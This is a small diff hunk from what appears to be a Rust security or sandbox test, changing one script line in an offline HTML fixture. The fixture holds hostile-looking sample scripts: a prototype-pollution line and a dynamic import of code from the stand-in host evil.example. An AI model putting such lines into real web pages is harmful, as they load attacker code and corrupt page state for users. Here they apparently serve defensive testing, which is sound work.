@@ -1756,7 +1756,7 @@ fn offline_top100_corpus_gate_and_pareto_invariants() {
             offline_html: concat!(
                 "<!doctype html><html><body><div id='sec'>ok</div>",
                 "<script>document.createElement('script');</script>",
-                "<script>document.createElement('iframe');</script>",
+                "<script>document.createElement('style');</script>",
                 "<script>Element.prototype.polluted = 1;</script>",
                 "<script>import('https://evil.example/x.js');</script>",
                 "</body></html>",
